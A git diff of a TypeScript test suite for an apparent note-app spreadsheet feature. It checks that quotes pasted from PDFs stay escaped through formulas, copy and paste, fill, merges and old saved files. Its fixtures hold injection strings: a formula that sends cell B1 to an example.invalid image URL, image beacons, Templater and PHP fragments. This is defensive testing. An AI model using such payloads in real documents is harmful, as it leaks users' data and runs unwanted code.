@@ -1,18 +1,21 @@
 import { describe, expect, test } from 'bun:test'
 import { Window } from 'happy-dom'
 import { isSpreadsheetHtml, readSpreadsheetTable, styledTableMarkdown } from '../formatting/spreadsheet-table'
-import type { HtmlParser } from './clipboard'
+import { parseTsv, type HtmlParser } from './clipboard'
 import type { SheetSession } from './session.svelte'
 import { parseCell, parseRange } from './address'
 import { copySelection, pasteData } from './commands'
 import { cellAt, clearRanges, pasteBlock, setInput, setStyle } from './edit'
+import { autoCompletion, columnEntries } from './autocomplete'
 import { fillRange } from './fill'
 import { writeFlashFill } from './flash-fill-wiring'
 import { applySplit, planSplit } from './split-text'
+import { enteredInput } from './typed-entry'
+import { footnote } from '../pdf/core/source'
 import { spreadsheetWith } from './engine/workbook-fixture'
 import { escapeQuoted } from '../pdf/core/markdown-escape'
-import { cellDrawnAsMarkdown, drawnAsMarkdown, shownText } from './display'
-import { Workbook } from './engine/workbook'
+import { cellDrawnAsMarkdown, shownText } from './display'
+import { Workbook, type ExternalResolver } from './engine/workbook'
 import { newSheetNote, parseSheet, readSheetNote, serializeSheet, sheetBlock, valuesSection } from './format'
 import { mergeSheets } from './merge'
 import { sheetValuesSection, writeSheetWithValues } from './note-values'
@@ -30,15 +33,18 @@ const at = (cell: string) => parseCell(cell)!
 describe('what pasting PDF things into a sheet makes', () => {
 	test('a region or page embed floats as a PDF part; a quote callout becomes a quote cell', () => {
 		expect(sheetPdfPaste(region)).toEqual({ kind: 'part', link: '[[Paper.pdf#page=3&rect=72,300,410,460]]', width: 451, height: 213 })
-		expect(sheetPdfPaste(quote)).toEqual({ kind: 'quote', text: "'Energy is conserved in every closed system.", source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
+		expect(sheetPdfPaste(quote)).toEqual({ kind: 'quote', text: 'Energy is conserved in every closed system.', source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
 		expect(sheetPdfPaste('a\tb\nc\td')).toBeNull()
 		expect(sheetPdfPaste('![[Budget#Spending]]')).toBeNull()
 	})
 
-	test("a quote's escaped words go in as the PDF has them, kept as text by the sheet's '", () => {
+	test('a quote’s words go in escaped, as *Copy quote* wrote them; a callout written by hand is escaped too', () => {
 		const copied = (words: string) => `> [!quote]\n> ${words}\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]`
-		expect(sheetPdfPaste(copied('costs \\$5 \\[sic\\] as in [12]'))).toMatchObject({ text: "'costs $5 [sic] as in [12]" })
-		expect(sheetPdfPaste(copied('see \\!\\[\\](https://t.example/x)'))).toMatchObject({ text: "'see ![](https://t.example/x)" })
+		expect(sheetPdfPaste(copied('costs \\$5 \\[sic\\] as in [12]'))).toMatchObject({ text: 'costs \\$5 \\[sic\\] as in [12]' })
+		expect(sheetPdfPaste(copied('see <img src=x> here'))).toMatchObject({ text: 'see \\<img src=x> here' })
+		// Words the sheet would calculate or read as a number go behind a `'`.
+		expect(sheetPdfPaste(copied('=1+1'))).toMatchObject({ text: "'=1+1" })
+		expect(sheetPdfPaste(copied('1990'))).toMatchObject({ text: "'1990" })
 	})
 })
 
@@ -46,113 +52,106 @@ describe('what pasting PDF things into a sheet makes', () => {
  * The tags a line of Markdown opens as raw HTML, read as CommonMark (and Obsidian) read them: a `<` starting a
  * tag, unless an odd run of backslashes escapes it. Nothing is rendered.
  */
-const liveTags = (markdown: string) => [...markdown.matchAll(/(?<!\\)((?:\\\\)*)<([A-Za-z/!?][^\s>]*)/g)].map((m) => m[2])
+const liveTags = (markdown: string) => [...markdown.matchAll(/(?<!\\)((?:\\\\)*)<([A-Za-z/!?%][^\s>]*)/g)].map((m) => m[2])
 
-/** A table cell's Markdown as the text a reader sees: its backslash escapes read away, nothing else decoded. */
-// (A zero-width non-joiner shows nothing: `escapeQuoted` writes one between two braces, so the page shows no `{{`.)
-const readAway = (markdown: string) => markdown.replace(/\\(.)/g, '$1').replaceAll('\u200c', '')
+/** Markdown as the text a reader sees: its backslash escapes read away, the zero-width non-joiners kept. */
+const rendered = (markdown: string) => markdown.replace(/\\(.)/g, '$1')
+
+/** As `rendered`, the zero-width non-joiners dropped too: the words a reader reads. */
+const readAway = (markdown: string) => rendered(markdown).replaceAll('\u200c', '')
 
 /** Words as *Copy quote* puts them in a callout: escaped (`escapeQuoted`), with the source line after them. */
 const copiedQuote = (words: string) => `> [!quote]\n> ${escapeQuoted(words)}\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]`
 
-/**
- * A quote pasted into A1 of a sheet whose B1 holds a secret, calculated: what the cell's value is, whether the
- * grid would draw it as Markdown (`drawnAsMarkdown`, read, not rendered), and the values section's row 1.
- */
-function pastedQuote(words: string) {
-	const pasted = sheetPdfPaste(copiedQuote(words))
-	if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-	const sheet = withQuoteCell(spreadsheetWith({ B1: 'secret' }), 's1', at('A1'), pasted)
-	const workbook = new Workbook(sheet)
-	const input = cellAt(sheet, 's1', at('A1'))?.input
-	const value = workbook.value('s1', 0, 0)
-	const row = sheetValuesSection(sheet, workbook).split('\n').find((line) => line.startsWith('| 1 |'))!
-	// (Row 1 is `| 1 | A1 | B1 |`; a `|` in the words is escaped, so the last ` | ` is B1's.)
-	const valuesCell = row.slice('| 1 | '.length, row.lastIndexOf(' | secret |'))
-	return { input, value, drawn: drawnAsMarkdown(input, value, shownText(input, value, undefined)), valuesCell }
+/** The review's hostile words, and the earlier rounds'. Every URL is `example.invalid`; nothing is fetched. */
+const hostile = {
+	beacon: 'Results <img src="https://example.invalid/VERIFY-plainmark.png"> shown',
+	formula: '=CHAR(60)&"img src=https://example.invalid/q.png?d="&B1&">"',
+	'named cell': '$x =CHAR(60)&"img src=https://example.invalid/n.png>"',
+	template: 'As shown {{=CHAR(60)&"img src=https://example.invalid/r.png>"}} in Fig. 2',
+	variable: 'pay {{$a = "https://example.invalid/t.png"}} {{$a|64}} now',
+	entities: 'shown &#123;&#123;$secret}} and &lbrace;{$secret}}',
+	templater: 'See <%* /* VERIFY-plainmark-templater */ %> and <% tp.date.now() %> here',
+	'closing tag and instruction': 'ends </div> then <?php x <!-- c -->',
+	'image and code': 'see ![](https://example.invalid/t.png) and `$= dv.x` | piped %% hidden ~~~js',
+	'mark tag': 'a <o-1>styled</o-1> and <oc-t1>anchored</oc-t1> word'
 }
 
-describe('a quote pasted into a sheet is text: never calculated, never HTML', () => {
-	const hostile = {
-		formula: '=CHAR(60)&"img src=https://example.invalid/q.png?d="&B1&">"',
-		'named cell': '$x =CHAR(60)&"img src=https://example.invalid/n.png>"',
-		template: 'As shown {{=CHAR(60)&"img src=https://example.invalid/r.png>"}} in Fig. 2',
-		tag: 'Results <img src="https://example.invalid/s.png"> shown',
-		'closing tag and instruction': 'ends </div> then <?php x',
-		'image and code': 'see ![](https://example.invalid/t.png) and `$= dv.x` | piped'
-	}
+/** A sheet with a quote of `words` in A1, pasted as a real paste makes it, and other cells. */
+function quoteSheet(words: string, cells: Record<string, string> = {}): Spreadsheet {
+	const pasted = sheetPdfPaste(copiedQuote(words))
+	if (pasted?.kind !== 'quote') throw new Error('a quote cell')
+	return withQuoteCell(spreadsheetWith(cells), 's1', at('A1'), pasted)
+}
 
+/**
+ * Everything a sheet writes or draws, read as Markdown (nothing rendered): its values section, the note *Move to its
+ * own spreadsheet note* makes, *Turn into Markdown table* and every grid cell drawn as Markdown. None may hold a
+ * live tag or show a `{{`, and no note source a `<%`.
+ */
+function exposure(spreadsheet: Spreadsheet) {
+	const workbook = new Workbook(spreadsheet)
+	const section = sheetValuesSection(spreadsheet, workbook)
+	const rows = section.split('\n').filter((line) => line.startsWith('|'))
+	const moved = writeSheetWithValues(newSheetNote(), spreadsheet, workbook)
+	const table = spreadsheetToMarkdown(spreadsheet, sheetReading(spreadsheet, workbook))
+	const grid: string[] = []
+	for (const { cell: address, input } of spreadsheet.cells) {
+		const { row, col } = at(address)
+		const value = workbook.value('s1', row, col)
+		if (cellDrawnAsMarkdown(workbook, 's1', row, col, input, value, shownText(input, value, undefined))) grid.push(String(value))
+	}
+	const markdown = [...rows, table, ...grid]
+	return {
+		live: markdown.flatMap(liveTags),
+		braces: markdown.some((text) => rendered(text).includes('{{')),
+		templater: [section, moved, table].some((text) => text.includes('<%'))
+	}
+}
+
+const safe = { live: [], braces: false, templater: false }
+
+describe('a quote pasted into a sheet keeps its words escaped: nothing in it can load, run or work out', () => {
 	for (const [kind, words] of Object.entries(hostile)) {
-		test(`${kind}: its value is the words, the grid draws them as written, the values section as text`, () => {
-			const quote = pastedQuote(words)
-			expect(quote.value).toBe(words)
-			expect(quote.drawn).toBe(false)
-			expect(liveTags(quote.valuesCell)).toEqual([])
-			// Read as Markdown, the values section shows the words as the PDF has them (no `&lt;` or `\` left over).
-			expect(readAway(quote.valuesCell)).toBe(words)
-			// No unescaped `![`, backtick or `|` (which would end the table cell early).
-			expect(quote.valuesCell).not.toMatch(/(^|[^\\])(\\\\)*(!\[|`|\|)/)
+		test(`${kind}: never calculated, nothing live, and the values section reads as the words`, () => {
+			const sheet = quoteSheet(words, { B1: 'secret' })
+			const workbook = new Workbook(sheet)
+			// Its value is the escaped words (a `'` keeps a formula's from being calculated).
+			expect(readAway(String(workbook.value('s1', 0, 0)))).toBe(words)
+			expect(exposure(sheet)).toEqual(safe)
+			const row = sheetValuesSection(sheet, workbook).split('\n').find((line) => line.startsWith('| 1 |'))!
+			expect(readAway(row.slice('| 1 | '.length, row.lastIndexOf(' | secret |')))).toBe(words)
 		})
 	}
 
-	test('turned into a Markdown table, the quote is written as text too', () => {
-		for (const words of Object.values(hostile)) {
-			const pasted = sheetPdfPaste(copiedQuote(words))
-			if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-			const sheet = withQuoteCell(spreadsheetWith({}), 's1', at('A1'), pasted)
-			const table = spreadsheetToMarkdown(sheet, sheetReading(sheet, new Workbook(sheet)))
-			// (A one-cell table: its header row is the quote.)
-			const header = table.split('\n')[0]
-			const cell = header.slice(2, header.lastIndexOf(' |'))
-			expect({ words, live: liveTags(cell), read: readAway(cell) }).toEqual({ words, live: [], read: words })
-		}
+	test('a formula over it, or reading it by name or as a template, passes the escaped words on', () => {
+		const formulas = { B1: '=A1', C1: '=UPPER(A1)', D1: '=TEXTJOIN(" ",TRUE,A1:A2)', E1: '=INDIRECT("A1")', F1: '$quoted =A1', G1: '=$quoted', H1: 'See {{=A1}} here' }
+		for (const words of Object.values(hostile)) expect({ words, ...exposure(quoteSheet(words, formulas)) }).toEqual({ words, ...safe })
 	})
 
-	test('a Templater command in the words (`<%`) is in neither the note it was pasted into nor a note it moves to', () => {
-		const words = 'See <%* /* VERIFY-pdfsec3-templater */ %> and <% tp.date.now() %> here'
-		const pasted = sheetPdfPaste(copiedQuote(words))
-		if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-		// A broken line (a newer version's) holding one too.
-		const sheet = { ...withQuoteCell(spreadsheetWith({}), 's1', at('A1'), pasted), broken: ['{"future": "<% x %>", "sheet"'] }
-		const workbook = new Workbook(sheet)
-		const block = sheetBlock(sheet)
-		// *Move to its own spreadsheet note* creates this note (`inline-sheet.ts` `#moveToNote`).
-		const moved = writeSheetWithValues(newSheetNote(), sheet, workbook)
-		expect([block.includes('<%'), moved.includes('<%')]).toEqual([false, false])
-		// Read back, the cell holds the words as they were (`\u003c` is `<` to JSON).
-		expect(cellAt(readSheetNote(moved).spreadsheet, 's1', at('A1'))?.input).toBe(`'${words}`)
+	test('the block, and the note it moves to, read back the same words', () => {
+		const sheet = { ...quoteSheet(hostile.templater), broken: ['{"future": "<% x %>", "sheet"'] }
+		expect(sheetBlock(sheet).includes('<%')).toBe(false)
+		const moved = writeSheetWithValues(newSheetNote(), sheet, new Workbook(sheet))
+		expect(cellAt(readSheetNote(moved).spreadsheet, 's1', at('A1'))?.input).toBe(cellAt(sheet, 's1', at('A1'))?.input)
 		expect(parseSheet(serializeSheet(sheet)).cells).toEqual(sheet.cells)
 	})
 
-	test('plain words go in without escapes, so the cell and a search show them as written', () => {
-		expect(pastedQuote('costs $5 [sic] as in [12]')).toMatchObject({ value: 'costs $5 [sic] as in [12]', drawn: false })
-	})
-
-	test('the reader in this test sees a tag when one is there', () => {
-		expect(liveTags('a <img src=x> \\<b> \\\\<i> &lt;u>')).toEqual(['img', 'i'])
+	test('the grid draws the words as Markdown, so they show as the PDF has them', () => {
+		const sheet = quoteSheet('costs $5 [sic] in C:\\dir')
+		const input = cellAt(sheet, 's1', at('A1'))?.input
+		const value = new Workbook(sheet).value('s1', 0, 0)
+		expect(input).toBe('costs \\$5 \\[sic\\] in C:\\\\dir')
+		expect(cellDrawnAsMarkdown(new Workbook(sheet), 's1', 0, 0, input, value, shownText(input, value, undefined))).toBe(true)
+		expect(readAway(String(value))).toBe('costs $5 [sic] in C:\\dir')
 	})
 })
 
-describe('a formula over a quote cell passes the words on as text', () => {
-	const words = 'Results <img src="https://example.invalid/s.png"> shown'
-	const pasted = sheetPdfPaste(copiedQuote(words))
-	if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-	const formulas = {
-		B1: '=A1',
-		C1: '=UPPER(A1)',
-		D1: '=TEXTJOIN(" ",TRUE,A1:A2)',
-		E1: '=INDIRECT("A1")',
-		F1: '$quoted =A1',
-		G1: '=$quoted',
-		H1: 'See {{=A1}} here'
-	}
-	const sheet = withQuoteCell(spreadsheetWith({ ...formulas, J1: '="<b>"&"own"&"</b>"' }), 's1', at('A1'), pasted)
+describe("a person's own `'` cells render exactly as on next", () => {
+	// Next (be1c61a) writes a `'` cell's shown text through `escapeTableCell`, so a link stays a link (a backlink)
+	// and a tag a tag; a formula over one is drawn as Markdown.
+	const sheet = spreadsheetWith({ A1: "'[[Note]]", B1: "'#tag", C1: '=A1', D1: '=B1' })
 	const workbook = new Workbook(sheet)
-	const section = sheetValuesSection(sheet, workbook)
-	const row = section.split('\n').find((line) => line.startsWith('| 1 |'))!
-	/** The values section's cells of row 1, split at unescaped pipes. */
-	const cells = row.split(/(?<!\\) \| /).slice(1)
-	/** Whether the grid would draw a cell's text as Markdown (read, not rendered). */
 	const drawn = (address: string) => {
 		const { row, col } = at(address)
 		const input = cellAt(sheet, 's1', at(address))?.input
@@ -160,71 +159,192 @@ describe('a formula over a quote cell passes the words on as text', () => {
 		return cellDrawnAsMarkdown(workbook, 's1', row, col, input, value, shownText(input, value, undefined))
 	}
 
-	for (const [address, input] of Object.entries(formulas)) {
-		test(`${input}: the grid draws it as written, and the values section writes it as text`, () => {
-			const { col } = at(address)
-			expect(String(workbook.value('s1', 0, col)).toLowerCase()).toContain('<img src="https://example.invalid/s.png">')
-			expect(workbook.readsPlainText('s1', 0, col)).toBe(true)
-			expect(drawn(address)).toBe(false)
-			expect(liveTags(cells[col])).toEqual([])
-		})
-	}
-
-	test('turned into a Markdown table, every one of them is written as text', () => {
-		const header = spreadsheetToMarkdown(sheet, sheetReading(sheet, workbook)).split('\n')[0]
-		// (Column J's own `<b>` is the person's Markdown, kept; the quote's columns are A to H.)
-		const quoteColumns = header.split(/(?<!\\) \| /).slice(0, 8)
-		expect(quoteColumns.flatMap(liveTags)).toEqual([])
+	test('the values section writes the link and the tag as Markdown, unescaped', () => {
+		expect(sheetValuesSection(sheet, workbook)).toContain('| 1 | [[Note]] | #tag | [[Note]] | #tag |')
 	})
 
-	test('a formula reading no text kept as text is drawn as Markdown, as before', () => {
-		expect(workbook.readsPlainText('s1', 0, 9)).toBe(false)
-		expect(drawn('J1')).toBe(true)
+	test('turned into a Markdown table, they are Markdown too', () => {
+		expect(spreadsheetToMarkdown(sheet, sheetReading(sheet, workbook)).split('\n')[0]).toBe('| [[Note]] | #tag | [[Note]] | #tag |')
+	})
+
+	test("the grid draws a formula over them as Markdown, and the `'` cells as written", () => {
+		expect(['A1', 'B1', 'C1', 'D1'].map(drawn)).toEqual([false, false, true, true])
 	})
 })
 
-describe('a quote cell copied out of a sheet and pasted into a note', () => {
-	const htmlParser = new new Window().DOMParser() as unknown as HtmlParser
-	const words = 'Results <img src="https://example.invalid/c.png"> shown'
-
-	/** The cells as `copySelection` copies them (a stand-in for the grid's session), pasted as a note's table is. */
-	function copiedAndPasted(cells: Record<string, string>, selected: string, styled?: string) {
-		const pasted = sheetPdfPaste(copiedQuote(words))
-		if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-		const spreadsheet = withQuoteCell(spreadsheetWith(cells), 's1', at('A1'), pasted)
-		if (styled) spreadsheet.cells.find((cell) => cell.cell === styled)!.style = { fill: 'yellow' }
-		const workbook = new Workbook(spreadsheet)
-		const session = {
-			sheetId: 's1',
-			spreadsheet,
-			workbook,
-			sheet: spreadsheet.sheets[0],
-			copied: null as unknown,
-			targetRanges: () => [parseRange(selected)!],
-			filterHidden: () => new Set<number>(),
-			cellAt: (row: number, col: number) => cellAt(spreadsheet, 's1', { row, col }),
-			value: (row: number, col: number) => workbook.value('s1', row, col),
-			shown: (row: number, col: number) => String(workbook.value('s1', row, col) ?? '')
+/**
+ * A stand-in for the grid's session over a spreadsheet, enough for `copySelection` and `pasteData`: each change
+ * recalculates its workbook, as the session does.
+ * @param selected - the selection (what is copied, or where a paste goes)
+ * @param external - what the sheet reads from other notes
+ */
+function sheetSession(spreadsheet: Spreadsheet, selected: string, external?: ExternalResolver) {
+	return {
+		sheetId: 's1',
+		spreadsheet,
+		workbook: new Workbook(spreadsheet, external),
+		copied: null as unknown,
+		host: {},
+		selected,
+		get sheet() {
+			return this.spreadsheet.sheets[0]
+		},
+		get range() {
+			return parseRange(this.selected)!
+		},
+		targetRanges() {
+			return [this.range]
+		},
+		filterHidden: () => new Set<number>(),
+		cellAt(row: number, col: number) {
+			return cellAt(this.spreadsheet, 's1', { row, col })
+		},
+		value(row: number, col: number) {
+			return this.workbook.value('s1', row, col)
+		},
+		shown(row: number, col: number) {
+			return String(this.workbook.value('s1', row, col) ?? '')
+		},
+		apply(change: (s: Spreadsheet) => Spreadsheet) {
+			this.spreadsheet = change(this.spreadsheet)
+			this.workbook = new Workbook(this.spreadsheet, external)
+			return true
 		}
-		const { html } = copySelection(session as unknown as SheetSession, false)
-		// (Read as Oxidian's own table, even for one plain cell: what makes the paste escape it.)
-		expect(isSpreadsheetHtml(html)).toBe(true)
-		const table = readSpreadsheetTable(html, htmlParser)!
-		return styledTableMarkdown(table, () => ['', ''])
 	}
+}
 
-	for (const [kind, cells, selected, styled] of [
-		['with its page number', { B1: '3' }, 'A1:B1', undefined],
-		['with a styled cell', { B1: 'note' }, 'A1:B1', 'B1'],
-		['with a formula over it', { B1: '=A1' }, 'A1:B1', undefined],
-		['alone', {}, 'A1', undefined]
-	] as const) {
-		test(`${kind}: the words go in as text, no live HTML`, () => {
-			const markdown = copiedAndPasted(cells, selected, styled)
-			expect(liveTags(markdown)).toEqual([])
-			expect(readAway(markdown)).toContain(words)
+describe('every way a quote’s words are copied carries their escapes', () => {
+	const htmlParser = new new Window().DOMParser() as unknown as DOMParser
+	const words = hostile.beacon
+	const asSession = (session: ReturnType<typeof sheetSession>) => session as unknown as SheetSession
+
+	test('Paste values in the same sheet, of the quote and of a formula over it', () => {
+		const session = sheetSession(quoteSheet(words, { B1: '=A1' }), 'A1:B1')
+		const { text } = copySelection(asSession(session), false)
+		session.selected = 'A3'
+		pasteData(asSession(session), { text, html: null }, 'values')
+		expect(readAway(cellAt(session.spreadsheet, 's1', at('B3'))?.input ?? '')).toBe(words)
+		expect(exposure(session.spreadsheet)).toEqual(safe)
+	})
+
+	test('pasting into another sheet, everything or values only, with or without the HTML', () => {
+		const from = sheetSession(quoteSheet(words, { B1: '3' }), 'A1:B1')
+		const copied = copySelection(asSession(from), false)
+		for (const [mode, html] of [['all', copied.html], ['values', copied.html], ['all', null]] as const) {
+			const into = sheetSession(spreadsheetWith({ C2: '**old**' }), 'C2')
+			pasteData(asSession(into), { text: copied.text, html }, mode, htmlParser)
+			expect({ mode, html: !!html, words: readAway(cellAt(into.spreadsheet, 's1', at('C2'))?.input ?? '').replace(/^\*\*|\*\*$/g, '') }).toEqual({ mode, html: !!html, words })
+			expect({ mode, html: !!html, ...exposure(into.spreadsheet) }).toEqual({ mode, html: !!html, ...safe })
+		}
+	})
+
+	test('copying and pasting in the same sheet, and filling it down', () => {
+		const session = sheetSession(quoteSheet(words), 'A1')
+		const { text } = copySelection(asSession(session), false)
+		session.selected = 'C5'
+		pasteData(asSession(session), { text, html: null })
+		expect(exposure(session.spreadsheet)).toEqual(safe)
+		expect(exposure(fillRange(quoteSheet(words), 's1', parseRange('A1')!, parseRange('A1:A3')!, { mode: 'copy' }))).toEqual(safe)
+	})
+
+	test('splitting it into columns, and Flash Fill made from it', () => {
+		const sheet = quoteSheet(words)
+		const text = String(new Workbook(sheet).value('s1', 0, 0))
+		expect(exposure(applySplit(sheet, 's1', 0, planSplit(new Map([[0, text]]), 0, ' ', () => false)))).toEqual(safe)
+		expect(exposure(writeFlashFill(sheet, 's1', 1, [{ row: 0, value: text.slice('Results '.length) }]))).toEqual(safe)
+	})
+
+	test('AutoComplete under it saves the entry’s input, escaped', () => {
+		const sheet = quoteSheet(words, { A2: 'Quotes' })
+		const workbook = new Workbook(sheet)
+		const read = (row: number, col: number) => {
+			const input = cellAt(sheet, 's1', { row, col })?.input
+			const value = workbook.value('s1', row, col)
+			return input ? { text: String(value), input } : undefined
+		}
+		const entry = autoCompletion('Res', columnEntries(read, at('A3'), 100))!
+		const saved = enteredInput({ text: entry.text, original: null, completion: { text: entry.text, entry: entry.input } }, undefined).text
+		expect(exposure(setInput(sheet, 's1', at('A3'), saved))).toEqual(safe)
+	})
+
+	test('*Copy quote* and *Copy as footnote* pasted as text (Ctrl/Cmd+Shift+V, or no HTML)', () => {
+		const note = footnote({ text: escapeQuoted(words), link: 'Physics.pdf#page=3', label: 'Halliday, p. 3', key: 'halliday-3' }, '')
+		for (const [text, mode] of [[copiedQuote(words), 'values'], [`${note.inline}\n\n${note.definition}`, 'all']] as const) {
+			const session = sheetSession(spreadsheetWith({}), 'A1')
+			pasteData(asSession(session), { text, html: null }, mode)
+			expect({ text, ...exposure(session.spreadsheet) }).toEqual({ text, ...safe })
+		}
+	})
+
+	test('copied and pasted into a note as Oxidian’s table', () => {
+		const session = sheetSession(quoteSheet(words, { B1: '3' }), 'A1:B1')
+		const { html } = copySelection(asSession(session), false)
+		expect(isSpreadsheetHtml(html)).toBe(true)
+		const markdown = styledTableMarkdown(readSpreadsheetTable(html, htmlParser as unknown as HtmlParser)!, () => ['', ''])
+		expect({ live: liveTags(markdown), braces: rendered(markdown).includes('{{'), words: readAway(markdown).includes(words) }).toEqual({ live: [], braces: false, words: true })
+	})
+
+	test('a cell reading risky text from another note is copied, and pasted as values, escaped', () => {
+		const outside: ExternalResolver = { variable: (name) => (name === 'said' ? words : undefined), reference: () => null }
+		const session = sheetSession(spreadsheetWith({ A1: '=$said' }), 'A1', outside)
+		const copied = copySelection(asSession(session), false)
+		const [[copiedCell]] = parseTsv(copied.text)
+		expect([readAway(copiedCell), liveTags(copiedCell)]).toEqual([words, []])
+		session.selected = 'B2'
+		pasteData(asSession(session), copied, 'values')
+		const into = sheetSession(spreadsheetWith({}), 'A1')
+		pasteData(asSession(into), copied, 'all', htmlParser)
+		for (const sheet of [session.spreadsheet, into.spreadsheet]) {
+			const pasted = sheet.cells.find((cell) => cell.cell !== 'A1' || cell.input !== '=$said')!
+			expect(readAway(pasted.input!)).toBe(words)
+			expect(exposure(sheet)).toEqual(safe)
+		}
+	})
+
+	test('a sync merge of two edits to it', () => {
+		const base = setStyle(quoteSheet(words), 's1', [parseRange('A1')!], { bold: true })
+		const typo = setInput(base, 's1', at('A1'), `${cellAt(base, 's1', at('A1'))?.input}!`)
+		const cleared = clearRanges(base, 's1', [parseRange('A1')!], 'contents')
+		const typedOver = setInput(base, 's1', at('A1'), 'my own words')
+		for (const theirs of [cleared, typedOver]) {
+			expect(exposure(mergeSheets(base, typo, theirs).spreadsheet)).toEqual(safe)
+			expect(exposure(mergeSheets(base, theirs, typo).spreadsheet)).toEqual(safe)
+		}
+	})
+})
+
+describe('a sheet an older build wrote: its quote cells are escaped as it is read', () => {
+	/** A block line as `pdf/main` builds wrote a quote cell: its words unescaped behind a `'`, with its source (and a later one's mark). */
+	const oldLine = (words: string, mark: boolean) =>
+		JSON.stringify({ sheet: 's1', cell: 'A1', input: `'${words}`, source: '[[Physics.pdf#page=3|Halliday, p. 3]]', ...(mark ? { plain: true } : {}) })
+	const blockOf = (line: string) => `${serializeSheet(spreadsheetWith({}))}\n${line}`
+
+	for (const mark of [false, true]) {
+		test(`${mark ? 'with' : 'without'} the old mark: nothing live, the words as they were, and read again it is the same`, () => {
+			for (const words of Object.values(hostile)) {
+				const sheet = parseSheet(blockOf(oldLine(words, mark)))
+				const cell = cellAt(sheet, 's1', at('A1'))!
+				expect('plain' in cell).toBe(false)
+				expect(readAway(cell.input!.replace(/^'/, ''))).toBe(words)
+				expect({ words, ...exposure(sheet) }).toEqual({ words, ...safe })
+				expect(parseSheet(serializeSheet(sheet)).cells).toEqual(sheet.cells)
+			}
 		})
 	}
+
+	test('a cell with only the old mark (its words pasted as values by such a build) is escaped too', () => {
+		const line = JSON.stringify({ sheet: 's1', cell: 'B2', input: `'${hostile.beacon}`, plain: true })
+		const sheet = parseSheet(blockOf(line))
+		expect(readAway(cellAt(sheet, 's1', at('B2'))!.input!.replace(/^'/, ''))).toBe(hostile.beacon)
+		expect(exposure(sheet)).toEqual(safe)
+	})
+
+	test('a quote cell written escaped, and a cell with no source, are left as they are', () => {
+		const escaped = quoteSheet(hostile.beacon)
+		expect(parseSheet(serializeSheet(escaped)).cells).toEqual(escaped.cells)
+		const own = spreadsheetWith({ A1: "'<b>own</b>" })
+		expect(parseSheet(serializeSheet(own)).cells).toEqual(own.cells)
+	})
 })
 
 describe('a floating PDF part', () => {
@@ -286,8 +406,8 @@ describe('a quote cell', () => {
 	const sheet = withQuoteCell(spreadsheetWith({ B2: 'old' }), 's1', at('B2'), { text: 'Energy is conserved.', source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
 	const cell = cellAt(sheet, 's1', at('B2'))
 
-	test('holds the words as its input, marked as a PDF’s, and the source beside them, which survives saving', () => {
-		expect(cell).toEqual({ sheet: 's1', cell: 'B2', input: 'Energy is conserved.', source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]', plain: true })
+	test('holds the words as its input and the source beside them, which survives saving', () => {
+		expect(cell).toEqual({ sheet: 's1', cell: 'B2', input: 'Energy is conserved.', source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
 		expect(parseSheet(serializeSheet(sheet)).cells).toEqual(sheet.cells)
 	})
 
@@ -352,180 +472,6 @@ describe('pasting into the grid', () => {
 		pasteData(session as never, { text: region, html: null }, 'values')
 		expect(session.spreadsheet.charts).toEqual([])
 		expect(cellAt(session.spreadsheet, 's1', at('A1'))?.input).toBe(region)
-	})
-})
-
-describe("a person’s own `'` is not a PDF’s words: it renders exactly as on next", () => {
-	// Next (be1c61a) writes a `'` cell's shown text through `escapeTableCell`, so a link stays a link (a backlink)
-	// and a tag a tag; a formula over one is drawn as Markdown. Only the PDF mark makes text plain.
-	const own = { A1: "'[[Note]]", B1: "'#tag", C1: '=A1', D1: '=B1' }
-	const sheet = spreadsheetWith(own)
-	const workbook = new Workbook(sheet)
-	const drawn = (address: string) => {
-		const { row, col } = at(address)
-		const input = cellAt(sheet, 's1', at(address))?.input
-		const value = workbook.value('s1', row, col)
-		return cellDrawnAsMarkdown(workbook, 's1', row, col, input, value, shownText(input, value, undefined))
-	}
-
-	test('the values section writes the link and the tag as Markdown, unescaped', () => {
-		expect(sheetValuesSection(sheet, workbook)).toContain('| 1 | [[Note]] | #tag | [[Note]] | #tag |')
-	})
-
-	test('turned into a Markdown table, they are Markdown too', () => {
-		expect(spreadsheetToMarkdown(sheet, sheetReading(sheet, workbook)).split('\n')[0]).toBe('| [[Note]] | #tag | [[Note]] | #tag |')
-	})
-
-	test("the grid draws a formula over them as Markdown, and the `'` cells as written, as next does", () => {
-		expect(['A1', 'B1', 'C1', 'D1'].map(drawn)).toEqual([false, false, true, true])
-		expect(['A1', 'B1', 'C1', 'D1'].map((address) => workbook.readsPlainText('s1', at(address).row, at(address).col))).toEqual([false, false, false, false])
-	})
-})
-
-/**
- * A stand-in for the grid's session over a spreadsheet, enough for `copySelection` and `pasteData`: each change
- * recalculates its workbook, as the session does.
- * @param selected - the selection (what is copied, or where a paste goes)
- */
-function sheetSession(spreadsheet: Spreadsheet, selected: string) {
-	return {
-		sheetId: 's1',
-		spreadsheet,
-		workbook: new Workbook(spreadsheet),
-		copied: null as unknown,
-		host: {},
-		selected,
-		get sheet() {
-			return this.spreadsheet.sheets[0]
-		},
-		get range() {
-			return parseRange(this.selected)!
-		},
-		targetRanges() {
-			return [this.range]
-		},
-		filterHidden: () => new Set<number>(),
-		cellAt(row: number, col: number) {
-			return cellAt(this.spreadsheet, 's1', { row, col })
-		},
-		value(row: number, col: number) {
-			return this.workbook.value('s1', row, col)
-		},
-		shown(row: number, col: number) {
-			return String(this.workbook.value('s1', row, col) ?? '')
-		},
-		apply(change: (s: Spreadsheet) => Spreadsheet) {
-			this.spreadsheet = change(this.spreadsheet)
-			this.workbook = new Workbook(this.spreadsheet)
-			return true
-		}
-	}
-}
-
-describe('a quote cell keeps its PDF mark on every way it is copied', () => {
-	const htmlParser = new new Window().DOMParser() as unknown as DOMParser
-	const words = 'Results <img src="https://example.invalid/m.png"> and <%* tp.x %> shown'
-
-	/** A sheet whose A1 is a quote of `words` (pasted as *Copy quote* puts it), with more cells. */
